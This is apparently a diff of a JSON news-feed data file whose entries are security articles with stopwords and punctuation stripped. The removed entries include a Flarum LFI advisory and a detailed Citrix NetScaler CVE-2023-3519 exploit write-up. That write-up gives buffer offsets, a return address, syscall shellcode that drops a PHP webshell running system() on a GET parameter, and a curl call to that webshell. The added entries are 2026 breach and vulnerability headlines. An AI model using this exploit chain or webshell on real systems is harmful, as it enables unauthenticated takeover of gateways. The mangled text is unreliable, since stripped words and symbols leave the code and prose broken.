p this blog post we seen small error library image manipulation used resulted ability leak contents any file disk we also shown php blind file oracle which originated ctf challenge real world applicability should kept mind when auditing php source code p p always customers our attack surface management platform first know when this vulnerability affected them we continue perform original security research effort inform our customers about zero day vulnerabilities their attack surface p",
-      "ts": 1795878806.407868
-    },
-    {
-      "norm": "advisory flarum lfi cve 2023 40033 h2 id summary summary h2 p attacker basic user forum account can specify malicious avatar url discloses contents arbitrary local files file system p h2 id impact impact h2 p attacker can read contents any local file attacker can also conduct blind ssrf attacks p h2 id affected software affected software h2 p following versions affected this vulnerability p ul li flarum framework 1 8 0 li ul h2 id product description product description h2 p flarum delightfully simple discussion platform your website s fast free easy use all features you need run successful community s also extremely extensible allowing ultimate customizability p h2 id solution solution h2 p upgrade latest version flarum framework 1 8 0 p p flarum href released advisory here vulnerability assigned cve 2023 40033 p h2 id blog post blog post h2 p blog post detailing steps taken discovery this vulnerability can found href 2023 08 28 leaking file contents blind file oracle flarum here p h2 id credits credits h2 p adam kues assetnote security research team p",
-      "ts": 1795878806.40787
-    },
-    {
-      "norm": "finding exploiting citrix netscaler buffer overflow cve 2023 3519 part 3 h1 id introduction introduction h1 p lot been written about recent citrix netscaler buffer overflow initial rush get information platform checks out customers some details may not been fully explained this post we hope rectify detailing full process initial announcement working exploit p p brief background vulnerability july 18 2023 citrix href unauthenticated remote code execution vulnerability citrix adc citrix gateway no details iocs provided we began reversing patch determine if applicable our platform our previous analyses available href href p we added python script demonstrating our exploit version code 13 1 48 47 code citrix netscaler github href some tweaks required other versions but we leave exercise reader p h1 id patch diffing patch diffing h1 p we started downloading configuring two most recent versions citrix netscaler which 13 1 48 47 13 1 49 13 some our href work we knew citrix gateway component handled code netscaler nsppe code binary this netscaler packet processing engine code nsppe code implements complete network stack along multiple http services we took patched 49 13 unpatched 48 47 versions these binaries decompiled them ghidra because binary so large we had tweak some ghidra decompilation settings ensure success p p we bumped up decompiler resources under edit tool options decompiler following p ul li cache size functions 2048 li li decompiler max payload mbytes 512 li li decompiler timeout seconds 900 li li max instructions per function 3000000 li ul p after decompiling each binary we generated bindiff file each one href ghidra extension these then compared bindiff we started looking each function had detected changes most these functions rather than compare them directly bindiff we took decompiled code functions ghidra compared them textually p p first notable function we found code ns aaa saml parse authn request code which unfortunately turned out red herring while patch did include fix memory corruption vulnerability this function there no immediately obvious way pivot remote code execution no cve been raised potential denial service possible result this vulnerability p p we kept looking comparing each function identified bindiff until we came across code ns aaa gwtest get event target names code we saw looked like additional length check patched version code p pre code class language cpp unpatched version if ivar3 1 ivar7 6 ivar3 ns aaa saml url decode pcvar1 param 2 pcvar8 local 38 if ivar3 0 uvar9 0x16000c else undefined param 2 ivar3 0 uvar9 0 patched version note ivar3 0x80 length check if ivar3 1 uvar8 6 uvar9 0x160010 ivar3 0x80 ivar3 ns aaa saml url decode pcvar1 param 2 ivar3 pcvar7 local 38 if ivar3 0 uvar9 0x16000c else undefined param 2 ivar3 0 uvar9 0 code pre p we traced calls code ns aaa gwtest get event target names code ghidra code ns aaa gwtest handler code which contained second part url code formssso code p pre code class language cpp if uvar7 0x6d726f66 return 0x20 0x6f7373736d726f66 formssso if puvar1 0x2020202020202020 0x6f7373736d726f66 return 0x20 if byte lvar2 0x10 0x20 0x3f return 0x20 lvar5 ns aaa gwtest get valid fsso server param 2 if lvar5 0 return 0xf43 code pre p looking bit further back call graph we found code ns aaa gwtest handler code called code ns vpn process unauthenticated request code here we found first part url code gwtest code p pre code class language cpp 0x2f7473657477672f gwtest if puvar5 0x2020202020202020 0x2f7473657477672f goto code r0x00743e2d code r0x00743e2d if ns async ctx 0 int ns async ctx 0x6c ulong ns async callers context size 0x28c panic async context id does not match expected context id ns async ctx aaa unauth gwtest ns async callers context size ns async callers context size 0xc0 if ns async ctx 0 if int ns async ctx 8 0x5310ff3 goto lab 0075c646 if ns async callers context size uint ns async ctx 0x68 0x610 int ns async ctx 0x6c ulong ns async callers context size 0xacu goto lab 00745ba5 ivar14 ns aaa gwtest handler local 58 local 50 0 local 80 0 code pre p we now had endpoint code gwtest formssso code but didn t know call do this we looked ghidra output code ns aaa gwtest get event target names code we found expected code event code query parameter which needed value either code start code code done code then checked code target code query parameter passed value vulnerable code ns aaa saml url decode code function cut down version this function included below p pre code class language cpp undefined8 ns aaa gwtest get event target names long param 1 long param 2 uint param 3 check event query parameter ivar3 strncmp event local 38 6 if ivar3 0 check value start ivar3 strncmp char lvar6 0x17 start 6 if ivar3 0 ivar3 strncmp char lvar6 0x17 done 5 check target query parameter s2 char lvar6 lvar5 ivar3 strncmp target s2 7 if ivar3 0 point value target query parameter pcvar1 s2 7 ivar3 ns aaa saml url decode pcvar1 param 2 code pre p we sent through following request caused server crash next step figure out way understand crash without getting too frustrated lack tooling p pre code class language bash curl k code pre h1 id debugging citrix netscaler debugging citrix netscaler h1 p biggest problem code nsppe code binary we trying analyse also responsible all network traffic out vm if we attach debugger while ssh session connection immediately severed this meant we had do everything vm console window which small didn t support copy paste occasionally spammed log messages other processes also meant we couldn t use any gdb plugins like peda aid exploit development p p luckily us vm included copy gdb gdbserver normally gdbserver used over tcp however also supports serial devices we added virtual serial device our vm tested out sending data over serial device worked without issue p p however when came gdb gdbserver connection would never work we suspected had something do file not being serial device macos side connection there no option gui vmware fusion configure device any other way but we found we could edit code vmx code file changed serial device following p pre code class language bash serial0 filetype network serial0 filename telnet 12345 serial0 present true code pre p this setup vmware listened tcp port 12345 host forwarded connection serial device vm we could now get full debugging session working gdb running locally peda installed p p first step suspending code pitboss code monitoring process this process automatically restarted code nsppe code if detected not responding suspend code pitboss code we attached gdb just left background p pre code class language bash root ns gdb p 27 1 996 root ns gnu gdb gdb 10 1 copyright c 2020 free software foundation inc license gplv3 gnu gpl version 3 later this free software you free change redistribute there no warranty extent permitted law type show copying show warranty details this gdb configured x86 64 unknown freebsd11 4 type show configuration configuration details bug reporting instructions please see find gdb manual other documentation resources online help type help type apropos word search commands related word attaching process 27 reading symbols netscaler pitboss no debugging symbols found netscaler pitboss reading symbols usr lib32 libnsapps so no debugging symbols found usr lib32 libnsapps so reading symbols usr lib32 libc so 7 no debugging symbols found usr lib32 libc so 7 reading symbols usr lib32 libcrypto so 8 no debugging symbols found usr lib32 libcrypto so 8 reading symbols usr lib32 libssl so 8 no debugging symbols found usr lib32 libssl so 8 reading symbols usr lib32 libm so 5 no debugging symbols found usr lib32 libm so 5 reading symbols libexec ld elf32 so 1 no debugging symbols found libexec ld elf32 so 1 switching lwp 100136 process 27 0x28414763 kevent usr lib32 libc so 7 1 stopped gdb p 27 code pre p we then free start debugging gdbserver we used serial device code dev cuau0 code transport attached code nsppe code p pre code class language bash root ns gdbserver dev cuau0 attach 453 code pre p host side we ran gdb loaded code nsppe code binary called code target remote 127 0 0 1 12345 code connect gdbserver p pre code class language bash gdb help type help type apropos word search commands related word gdb peda file unpatched nsppe reading symbols unpatched nsppe no debugging symbols found unpatched nsppe gdb peda target remote 127 0 0 1 12345 remote debugging using 127 0 0 1 12345 registers rax 0x0 rbx 0x117802860 0x0 rcx 0x114c11000 0x10a865b80 0x11aaaaaa rdx 0xda rsi 0xfd rdi 0x114c4ecc0 0x0 rbp 0x7fffffffe8e0 0x7fffffffe940 0x7fffffffe970 0x7fffffffe9a0 0x7fffffffe9b0 0x7fffffffe9e0 rsp 0x7fffffffe8c0 0x0 rip 0x1e418c6 0x4d30c383483b8b4c r8 0x803962000 0x0 r9 0x1f46a r10 0x1 r11 0x119204000 0xfa00 r12 0x93dc568 r13 0x2c93000 0x0000000002c93000 r14 0x1 r15 0x114c4ecc0 0x0 eflags 0x246 carry parity adjust zero sign trap interrupt direction overflow code 0x1e418c0 vc idle poll 64 test eax eax 0x1e418c2 vc idle poll 66 jne 0x1e418d5 vc idle poll 85 0x1e418c4 vc idle poll 68 pause 0x1e418c6 vc idle poll 70 mov r15 qword ptr rbx 0x1e418c9 vc idle poll 73 add rbx 0x30 0x1e418cd vc idle poll 77 test r15 r15 0x1e418d0 vc idle poll 80 jne 0x1e418b0 vc idle poll 48 0x1e418d2 vc idle poll 82 xor r14d r14d stack 0000 0x7fffffffe8c0 0x0 0008 0x7fffffffe8c8 0x0 0016 0x7fffffffe8d0 0x93dc568 0024 0x7fffffffe8d8 0x8000000000000000 0032 0x7fffffffe8e0 0x7fffffffe940 0x7fffffffe970 0x7fffffffe9a0 0x7fffffffe9b0 0x7fffffffe9e0 0040 0x7fffffffe8e8 0x15c3f89 0x467850fc085 0048 0x7fffffffe8f0 0x7fffffffe920 0x0 0056 0x7fffffffe8f8 0xf668e5 0x1be41c085 legend code data rodata value stopped reason sigstop 0x0000000001e418c6 vc idle poll code pre p although setup not perfect there still occasionally issues where single stepping instructions certain locations caused program behave differently this still much better than tiny console window p h1 id dissecting crash dissecting crash h1 p we set breakpoint code ns aaa gwtest get valid fsso server code sent through payload we stepped through function call up where called vulnerable function code ns aaa gwtest get event target names code p pre code class language bash 0xc7fa7c ns aaa gwtest get valid fsso server 60 mov dword ptr rbp 0xc 0x0 0xc7fa83 ns aaa gwtest get valid fsso server 67 lea rsi rbp 0xa0 0xc7fa8a ns aaa gwtest get valid fsso server 74 lea rdx rbp 0x1c 0xc7fa8e ns aaa gwtest get valid fsso server 78 call 0xc82bb0 ns aaa gwtest get event target names 0xc7fa93 ns aaa gwtest get valid fsso server 83 test eax eax 0xc7fa95 ns aaa gwtest get valid fsso server 85 je 0xc7fa9b ns aaa gwtest get valid fsso server 91 0xc7fa97 ns aaa gwtest get valid fsso server 87 xor ebx ebx 0xc7fa99 ns aaa gwtest get valid fsso server 89 jmp 0xc7fac7 ns aaa gwtest get valid fsso server 135 code pre p stepping over this call frequently resulted unrelated errors fix this we set breakpoint just after call code 0xc7fa93 code instead when we ran exploit again we saw corrupted call stack but application had not yet crashed this can seen snippet below code backtrace code command shows call stack filled code 0x41 code code code character we used payload p pre code class language bash code 0xc7fa83 ns aaa gwtest get valid fsso server 67 lea rsi rbp 0xa0 0xc7fa8a ns aaa gwtest get valid fsso server 74 lea rdx rbp 0x1c 0xc7fa8e ns aaa gwtest get valid fsso server 78 call 0xc82bb0 ns aaa gwtest get event target names 0xc7fa93 ns aaa gwtest get valid fsso server 83 test eax eax 0xc7fa95 ns aaa gwtest get valid fsso server 85 je 0xc7fa9b ns aaa gwtest get valid fsso server 91 0xc7fa97 ns aaa gwtest get valid fsso server 87 xor ebx ebx 0xc7fa99 ns aaa gwtest get valid fsso server 89 jmp 0xc7fac7 ns aaa gwtest get valid fsso server 135 0xc7fa9b ns aaa gwtest get valid fsso server 91 lea rbx rbp 0xa0 stack 0000 0x7fffffffc120 0x0 0008 0x7fffffffc128 0x0 0016 0x7fffffffc130 repeats 200 times 0024 0x7fffffffc138 repeats 192 times 0032 0x7fffffffc140 repeats 184 times 0040 0x7fffffffc148 repeats 176 times 0048 0x7fffffffc150 repeats 168 times 0056 0x7fffffffc158 repeats 160 times gdb peda backtrace 0 0x0000000000c7fa93 ns aaa gwtest get valid fsso server 1 0x4141414141414141 2 0x4141414141414141 3 0x4141414141414141 4 0x4141414141414141 5 0x00000000034a0020 ns cvm cardinbulkqhead 6 0x0000000000000000 code pre p we knew length check 128 bytes patched version so we updated payload multiples code b code code c code code d code towards suspected end buffer our goal find much space we had fill before overwriting return address less haphazard approach such binary search may been quicker here but we had good visibility addresses did not change between runs eventually we ran payload code 160 b 8 c 8 d 8 code saw code 0x4343434343434343 code 8 code c code bytes filled return address this can seen below p pre code class language bash breakpoint 3 0x0000000000c7fa93 ns aaa gwtest get valid fsso server gdb peda backtrace 0 0x0000000000c7fa93 ns aaa gwtest get valid fsso server 1 0x4343434343434343 2 0x4444444444444444 3 0x00000000034a0020 ns cvm cardinbulkqhead 4 0x0000000002f75a01 ns default partition 5 0x00000000034ab320 6 0x0000000000000000 code pre p this meant we had buffer 168 bytes followed address we wanted return since stack marked executable we decided jump start buffer code 0x7fffffffc130 code we put together following payload four code nop code instructions shellcode return address rest padded fill up 168 bytes p pre code class language py shellcode b x90 x90 x90 x90 return address b x30 xc1 xff xff xff x7f x00 x00 padding b 168 len shellcode payload shellcode padding return address code pre p attempts made url encode all bytes but we would later learn there bug url decoding which affects bytes greater than code 0xa0 code we chose only url encode few characters adding troublesome bytes list we encountered them we ran exploit continued execution breakpoint until end function upon returning we found execution neatly start four code nop code instructions p pre code class language bash breakpoint 3 0x0000000000c7fa93 ns aaa gwtest get valid fsso server gdb peda finish run till exit 0 0x0000000000c7fa93 ns aaa gwtest get valid fsso server code 0x7fffffffc12a add byte ptr rax al 0x7fffffffc12c add byte ptr rax al 0x7fffffffc12e add byte ptr rax al 0x7fffffffc130 nop 0x7fffffffc131 nop 0x7fffffffc132 nop 0x7fffffffc133 nop 0x7fffffffc134 rex b code pre h1 id exiting cleanly exiting cleanly h1 p order add check this vulnerability our platform exploit execute without interrupting service we needed some shellcode would clean up after exploit enable application continue normal operation do this we set breakpoint code ns aaa gwtest get valid fsso server code inspected call stack before overflow triggered this would help us understand where execution would continue under normal circumstances p pre code class language bash breakpoint 4 0x0000000000c7fa44 ns aaa gwtest get valid fsso server gdb peda backtrace 0 0x0000000000c7fa44 ns aaa gwtest get valid fsso server 1 0x0000000000c7f4b2 ns aaa gwtest handler 2 0x0000000000743e6d ns vpn process unauthenticated request 3 0x000000000078245b ns aaa cookie valid 4 0x00000000007923c3 ns aaa client handler 5 0x0000000001e14f89 nshttp handler 6 0x000000000113aa27 nsssl handlepkt 7 0x00000000014e524d ns sslsendhttpdatapkts 8 0x00000000014e6d5e ssl3 accept 9 0x00000000014d34f5 ssl input 10 0x000000000113a7cc nsssl handler 11 0x000000000113a412 nsssl generic handler 12 0x0000000001e5aeb0 nstcp input 13 0x0000000001e4bc5a handlel4session 14 0x0000000001e48c21 dispatch tcp 15 0x0000000001e41e6c nic rx flush pipeline 16 0x0000000001e41c09 vc poll 17 0x00000000015c858f ns netio 18 0x00000000015c8422 packet engine 19 0x0000000001a5ffb5 ns enter main 20 0x0000000001a643dd main 21 0x00000000004002db start code pre p we continued execution stopped when we reached shellcode this point we looked 20 64 bit words top stack see if any matched return addresses we saw previous backtrace code 0x7fffffffc210 code we saw pushed code rbp code value followed return address code ns vpn process unauthenticated request code p pre code class language bash 0x00007fffffffc130 gdb peda x 20g rsp 0x7fffffffc1e0 0x0000000000000020 0x00000000034ab344 0x7fffffffc1f0 0x0000000002f75a01 0x00000000034ab320 0x7fffffffc200 0x0000000000000000 0x0000000000000001 0x7fffffffc210 0x00007fffffffd430 0x0000000000743e6d matches ns vpn process unauthenticated request 0x7fffffffc220 0x00007fffffffc270 0x0000000001dda811 0x7fffffffc230 0x00007fffffffc280 0x0000000001dda811 0x7fffffffc240 0x00007fffffffc4a8 0x0000000000007fff 0x7fffffffc250 0x00007fffffffc6b8 0x0000000000007fff 0x7fffffffc260 0x0000000000000005 0x000000000234bd3e 0x7fffffffc270 0x0000000000007fff 0x0000000000000000 code pre p subtracting current code rsp code value code 0x7fffffffc1e0 code target code rsp code value code 0x7fffffffc210 code gave us difference code 0x30 code we then added following assembly instruction shellcode this would increment stack pointer pop stored base pointer then continue execution code ns vpn process unauthenticated request code p pre code class language py shellcode b x48 x83 xc4 x30 add rsp 0x30 shellcode b x5d pop rbp shellcode b xc3 ret code pre p we ran exploit stepped through shellcode right up until code ret code instruction looked call stack you can see below everything looked good this stage we able run exploit repeatedly without interrupting service p pre code class language bash code 0x7fffffffc12f add byte ptr rax 0x48909090 dl 0x7fffffffc135 add esp 0x30 0x7fffffffc138 pop rbp 0x7fffffffc139 ret 0x7fffffffc13a rex b 0x7fffffffc13b rex b 0x7fffffffc13c rex b 0x7fffffffc13d rex b legend code data rodata value 0x00007fffffffc139 gdb peda backtrace 0 0x00007fffffffc139 1 0x0000000000743e6d ns vpn process unauthenticated request 2 0x000000000078245b ns aaa cookie valid 3 0x00000000007923c3 ns aaa client handler 4 0x0000000001e14f89 nshttp handler 5 0x000000000113aa27 nsssl handlepkt 6 0x00000000014e524d ns sslsendhttpdatapkts 7 0x00000000014e6d5e ssl3 accept 8 0x00000000014d34f5 ssl input 9 0x000000000113a7cc nsssl handler 10 0x000000000113a412 nsssl generic handler 11 0x0000000001e5aeb0 nstcp input 12 0x0000000001e4bc5a handlel4session 13 0x0000000001e48c21 dispatch tcp 14 0x0000000001e41e6c nic rx flush pipeline 15 0x0000000001e41c09 vc poll 16 0x00000000015c858f ns netio 17 0x00000000015c8422 packet engine 18 0x0000000001a5ffb5 ns enter main 19 0x0000000001a643dd main 20 0x00000000004002db start code pre h1 id writing exploit writing exploit h1 p we now had reliable starting point all we had do write shellcode would execute arbitrary commands approach we settled write small webshell file then call separate request do this we modified payload start filename file contents we also had update return address land after this point buffer we now had following shellcode p pre code class language py shellcode b shellcode b var vpn theme x php x00 21 bytes shellcode b php system get 0 x00 27 bytes shellcode b x48 x83 xc4 x30 add rsp 0x30 shellcode b x5d pop rbp shellcode b xc3 ret code pre p unfortunately when we looked buffer null byte had been inserted midway through p pre code class language bash gdb peda x 3s 0x7fffffffc130 0x7fffffffc130 var vpn theme x php 0x7fffffffc145 php system 0x7fffffffc152 get 0 code pre p fix this we added some padding last which would converted null byte shellcode now following p pre code class language py shellcode b shellcode b var vpn theme x php x00 21 bytes shellcode b aaaaaaaaaaaaa 13 bytes shellcode b php system get 0 x00 27 bytes shellcode b x48 x83 xc4 x30 add rsp 0x30 shellcode b x5d pop rbp shellcode b xc3 ret code pre p first stage exploit would making code open code syscall get file descriptor since netscaler based freebsd we would using x64 system v abi calling convention first three arguments call would registers code rdi code code rsi code code rdx code syscall number would code rax code would triggered via code syscall code instruction p p begin we copy code rsp code code rdi code then subtract code 0xb0 code so points start code var vpn theme x php code p pre code class language py shellcode b x48 x89 xe7 mov rdi rsp shellcode b x48 x81 xef xb0 x00 x00 x00 sub rdi 0xb0 code pre p next we needed set code flags code argument we wanted code o creat o wronly code create file open writing small gotcha when looking up these constants ensure you get freebsd values not linux ones linux code o creat code code 0x100 code but freebsd code 0x200 code p pre code class language py shellcode b xbe x01 x02 x00 x00 mov esi 0x201 code pre p final argument we set code mode code code 0x1ff code which corresponds code 777 code file mode p pre code class language py shellcode b xba xff x01 x00 x00 mov edx 0x1ff code pre p lastly we set code rax code register open syscall number which freebsd 5 we could then execute syscall p pre code class language py shellcode b xb8 x05 x00 x00 x00 mov eax 0x5 shellcode b x0f x05 syscall code pre p next we needed make code write code syscall since code rax code should hold file descriptor returned code open code syscall we copied code rdi code register we then did same code rsp code trick before get pointer file contents into code rsi code register lastly we put file size bytes code 0x1a code into code rdx code register p pre code class language py shellcode b x48 x89 xc7 mov rdi rax shellcode b x48 x89 xe6 mov rsi rsp shellcode b x48 x81 xee x8e x00 x00 x00 sub rsi 0x8e shellcode b xba x1a x00 x00 x00 mov edx 0x1a shellcode b xb8 x04 x00 x00 x00 mov eax 0x4 shellcode b x0f x05 syscall code pre p next we made code close code syscall first only argument code rdi code file descriptor which unchanged previous call so all we needed do set code rax code register execute code syscall code instruction p pre code class language py shellcode b xb8 x06 x00 x00 x00 mov rax 0x6 shellcode b x0f x05 syscall code pre p this stage we now had full payload which shown below p pre code class language py shellcode b shellcode b var vpn theme x php x00 21 bytes shellcode b aaaaaaaaaaaaa 13 bytes shellcode b php system get 0 x00 27 bytes open syscall shellcode b x48 x89 xe7 mov rdi rsp shellcode b x48 x81 xef xb0 x00 x00 x00 sub rdi 0xb0 shellcode b xbe x01 x02 x00 x00 mov esi 0x201 shellcode b xba xff x01 x00 x00 mov edx 0x1ff shellcode b xb8 x05 x00 x00 x00 mov eax 0x5 shellcode b x0f x05 syscall write syscall shellcode b x48 x89 xc7 mov rdi rax shellcode b x48 x89 xe6 mov rsi rsp shellcode b x48 x81 xee x8e x00 x00 x00 sub rsi 0x8e shellcode b xba x1a x00 x00 x00 mov edx 0x1a shellcode b xb8 x04 x00 x00 x00 mov eax 0x4 shellcode b x0f x05 syscall close syscall shellcode b xb8 x06 x00 x00 x00 mov rax 0x6 shellcode b x0f x05 syscall cleanup shellcode b x48 x83 xc4 x30 add rsp 0x30 shellcode b x5d pop rbp shellcode b xc3 ret shellcode encoded tweaked url encode shellcode return address b x6d xc1 xff xff xff x7f x00 x00 return address encoded tweaked url encode return address padding b 168 len shellcode payload shellcode encoded padding return address encoded code pre p after executing this we could call webshell follows p pre code class language bash curl kv freebsd ns 11 4 netscaler 13 1 freebsd 11 4 netscaler 13 1 0 2596b10c4 rs 131 48 41 rtm sat jun 3 00 57 48 pdt 2023 root sjc bld bsd114 232 usr obj usr home build adc usr src sys ns64 amd6 code pre p note response this cached netscaler only way we could find clear cache restart also running code netscaler nsapimgr wr sh ys call ns ic flush code bit more work would required make this work one shot but purpose proving exploitability this all we needed p h1 id final thoughts final thoughts h1 p this post we saw almost textbook example stack based buffer overflow initial flaw unbounded copy but this exacerbated having no other mitigations stack executable address space not randomised there no stack canaries gateway application bundled network stack rather than separate process less privileges no special configuration required popularity this appliance this vulnerability had huge impact p p we also saw importance good tooling our previous research citrix gateway definitely slowed not having decent debugging setup even this case where we had everything setup 30 second restart time between crashes big dampener fast we could develop exploit p p always customers our href surface management platform been notified presence this vulnerability we continue perform original security research effort inform our customers about zero day n day vulnerabilities their attack surface p",
-      "ts": 1795878806.407872
-    },
-    {
       "norm": "college board confirms data breach after unauthorized password changes college board confirmed suffered data breach after students reported unexpected password changes thanksgiving organization said threat actors gained access account registration financial aid application systems",
       "ts": 1795908436.0861826
     },
@@ -1536,19 +1288,183 @@
     {
       "norm": "woolworths cyber attack exposes personal information 14 million australians woolworths group disclosed cyber incident december 4 warning customers personal details rewards points balances may been breached",
       "ts": 1796431460.5182228
+    },
+    {
+      "norm": "critical jetbrains teamcity flaw lets attackers hijack build agents without authentication jetbrains wednesday disclosed critical security flaw impacting premises versions teamcity could exploited bypass authentication take over authorized build agents vulnerability tracked cve 2026 136858 carries cvss score 9 1 out maximum 10 0 if exploited this vulnerability may allow unauthenticated attacker who can reach teamcity server",
+      "ts": 1796484054.6896725
+    },
+    {
+      "norm": "gl inet admits using reverse shells routers during breach response gl inet confirmed initiated reverse shell connections customer routers while responding november security breach using ip address security researchers had previously flagged suspicious",
+      "ts": 1796484061.712631
+    },
+    {
+      "norm": "ctm360 fake google play app store pages push casino scams",
+      "ts": 1796484061.7126524
+    },
+    {
+      "norm": "data breach woolworths may australia s biggest ever up 14 million customers exposed hackers stolen names dates birth addresses more woolworths database holding up 14 million everyday rewards members details read more my article hot security blog",
+      "ts": 1796484061.712657
+    },
+    {
+      "norm": "google chrome distrust p 256 ca keys march 2027 amid growing cryptography concerns google chrome plans stop trusting websites whose certificate chains rely certificate authority ca key uses ecdsa p 256 one most common key types web starting march 15 2027 date under plan google announced yesterday visitors affected site see full page warning instead page trigger ca s key chain not",
+      "ts": 1796484061.712661
+    },
+    {
+      "norm": "state cybersecurity age ai insights innovations companies shaping comes next featuring cybersecurity entering period rapid change cloud environments interconnected applications digital assets ai systems expanding attack surface while attackers using more sophisticated methods exploit identities vulnerabilities gaps visibility same time organizations",
+      "ts": 1796484061.7126648
+    },
+    {
+      "norm": "hackers exploit 10 veeam openemr vulnerabilities active cyberattacks canadian centre cyber security warned two now patched security flaws impacting service provider console come under active exploitation wild vulnerabilities which patched veeam august 2026 version 9 3 0 35057 listed below cve 2026 58072 cvss score 9 0 vulnerability allowing arbitrary file write management server which",
+      "ts": 1796484061.7126687
+    },
+    {
+      "norm": "commercial iphone spyware ultramob went undetected apple s app store six months previously unknown italian spyware vendor named robco spa managed sneak spyware app into apple app store where managed stay undetected six months according findings italian digital rights group osservatorio nessuno spyware dubbed ultramob available app marketplace under name mysupport targeted iphone users italy statistics",
+      "ts": 1796484061.7126718
+    },
+    {
+      "norm": "cisa warns 3 critical pingidm azure api management flaws under active exploitation u s cybersecurity infrastructure security agency cisa friday added three flaws impacting ping identity pingidm formerly forgerock identity management microsoft azure api management known exploited vulnerabilities kev catalog giving federal agencies time till december 7 2026 patch them vulnerabilities listed below cve 2026 80325 cvss score 9 3",
+      "ts": 1796484061.7126744
+    },
+    {
+      "norm": "attackers exploit acronis backup plugin vulnerability cve 2026 87887 p attackers exploited incorrect authorization vulnerability cve 2026 87887 acronis backup add ons cpanel webhost manager whm plesk company warns exploitation this vulnerability been detected wild limited targeted attacks against acronis backup plugin cpanel whm deployments acronis wrote security advisory cve 2026 87887 cvss score 7 5 stems improper authorization allows unauthenticated attackers remotely access sensitive information without any user interaction href rel nofollow more span class meta nav span p p post href exploit acronis backup plugin vulnerability cve 2026 87887 appeared first href net security p",
+      "ts": 1796484061.712678
+    },
+    {
+      "norm": "jetbrains teamcity vulnerability exploited one day after disclosure p tracked cve 2026 136858 flaw allows attackers impersonate build agent intercept builds assigned p p post href teamcity vulnerability exploited one day after disclosure appeared first href",
+      "ts": 1796484061.7126815
+    },
+    {
+      "norm": "hackers now exploiting critical veeam flaws patched august two critical severity veeam vulnerabilities patched august now being actively exploited attacks according canadian centre cyber security",
+      "ts": 1796484061.7126849
+    },
+    {
+      "norm": "uk advances targeted ransomware payment ban p public sector organizations critical infrastructure operators banned paying ransoms larger firms must report attacks p p post href advances targeted ransomware payment ban appeared first href",
+      "ts": 1796484061.712689
+    },
+    {
+      "norm": "method security raises 140 million deploy ai cyber defense restricted environments p method announced 140 million series b financing led thrive capital elad gil participation existing investors andreessen horowitz general catalyst pax ventures well investors 137 ventures glynn capital positive sum cognition ventures funding expand method s engineering deployment teams bringing platform more organizations responsible america s economic national security ai agents fundamentally changing balance cyber power href rel nofollow more span class meta nav span p p post href security raises 140 million deploy ai cyber defense restricted environments appeared first href net security p",
+      "ts": 1796484061.7126935
+    },
+    {
+      "norm": "enisa joins cisa mitre top level root cve program enisa now co responsible governance coordination operational oversight cve program",
+      "ts": 1796484061.7126973
+    },
+    {
+      "norm": "meta faces massive eu fine over facebook instagram scam ads european commission warned meta thursday could face fine up 6 total worldwide annual turnover failing protect instagram facebook users millions scam advertisements billions impressions",
+      "ts": 1796484061.7127004
+    },
+    {
+      "norm": "doordash breached attackers using ai user data accessed p attackers using automated ai tools broke into doordash systems accessed users information company disclosed doordash largest food delivery service united states app connects customers local restaurants stores uses independent couriers which calls dashers bring them their orders company also owns wolt deliveroo operates more than 40 countries november we discovered unauthorized actors used ai tools href rel nofollow more span class meta nav span p p post href breached attackers using ai user data accessed appeared first href net security p",
+      "ts": 1796484061.7127037
+    },
+    {
+      "norm": "aws announces continuum capabilities boost ai security aws re invent amazon web services unveiled security features previously available only organizations glasswing daybreak making them accessible enterprises",
+      "ts": 1796484061.7127078
+    },
+    {
+      "norm": "github history exposes two years chinese espionage orders p threat actor managed implants public repositories targeting victims 23 countries gitdoor graphdoor backdoors p p post href history exposes two years chinese espionage orders appeared first href",
+      "ts": 1796484061.7127116
+    },
+    {
+      "norm": "preview crypto crack wasn t plus bonus rsa cracked internet broken end days even elon musk spreading rumours over thanksgiving weekend truth turned out lot stranger attack would need quantum computer so big there may not enough matter universe build paul ducklin gets up his soapbox about secretive disclosure cryptic websites boy who cried quantum",
+      "ts": 1796484061.7127156
+    },
+    {
+      "norm": "ai attacker behavior cyber risk look ahead our 2027 predictions webinar p style direction ltr span style font size undefined who accountable when ai agent acts own do you investigate attack uses legitimate accounts shared tools when vulnerabilities surface faster than teams can assess them where should you intervene first span p p style direction ltr span style font size undefined rapid7 s annual security predictions webinar returns december 10 take those questions set out they mean 2027 planning our panel brings together expertise threat intelligence emerging technology business strategy geopolitical risk discuss forces influencing cybersecurity span p p style direction ltr href lp rapid7 2027 cybersecurity predictions utm source blog utm medium webcast utm content webinar rapid7 2027 cybersecurity predictions utm term blog1 utm campaign global pla rapid7 2027 security predictions prospect eng target self span style font size undefined register rapid7 s 2027 security predictions webinar span p h2 style direction ltr exploring pressures shaping cybersecurity 2027 h2 p style direction ltr span style font size undefined organizations explore more autonomous uses ai conversation widening include responsibilities come giving technology greater access authority alongside potential improve security operations ai raises questions about organizations oversee actions understand limits manage consequences when something goes wrong influence speed economics cybercrime adds another dimension those decisions span p p style direction ltr span style font size undefined changes attacker behavior also challenge familiar ways understanding threats shared tools legitimate accounts overlapping techniques can complicate picture particularly when criminal activity espionage geopolitical interests intersect meanwhile faster vulnerability discovery puts further pressure organizations understand their environments decide where intervention make greatest difference span p p style direction ltr span style font size undefined these broad themes frame discussion grounded research experience room examine uncertainty challenge assumptions our span href blog post 2026 cybersecurity predictions wrong right target self span style font size undefined recent review 2026 predictions span span style font size undefined shows looking carefully evidence includes recognizing where convincing argument needs qualification span p h2 style direction ltr bringing research technology business perspectives together h2 p style direction ltr span style font size undefined christiaan beek vice president rapid7 intelligence more than 20 years experience across cybersecurity research intelligence gathering data science he leads rapid7 s strategic intelligence research gathering correlating visualizing threat data developing research techniques publishing findings before joining rapid7 he led strategic intelligence research trellix mcafee he contributes mitre att ck framework rapid7 s attackerkb other open source frameworks span p p style direction ltr span style font size undefined rik ferguson vice president security intelligence rapid7 brings more than three decades experience technology exploring reshapes society business government criminal opportunities emerge along way he conducts original research represents rapid7 internationally through conferences media commentary customer conversations founding special advisor europol s european cybercrime centre rik joins our predictions conversation first time this year span p p style direction ltr span style font size undefined sabeen malik vice president global government affairs public policy rapid7 leads company s government relations activities global corporate regulatory government relations strategies her background spans public private sectors including roles thumbtack google united states department state where she served senior technology policy advisor her expertise covers digital economy technology policy emerging technology trends span p p style direction ltr span style font size undefined together their backgrounds connect detail threat research wider conditions shaping technology adoption business risk giving discussion breadth reflects decisions security leaders face span p p style direction ltr span style font size undefined conversation hosted cybersecurity journalist dan raywood whose career includes more than 17 years covering industry publications such sc magazine infosecurity magazine former analyst 451 research chair ot security forum dan brings journalist s perspective extensive experience exploring 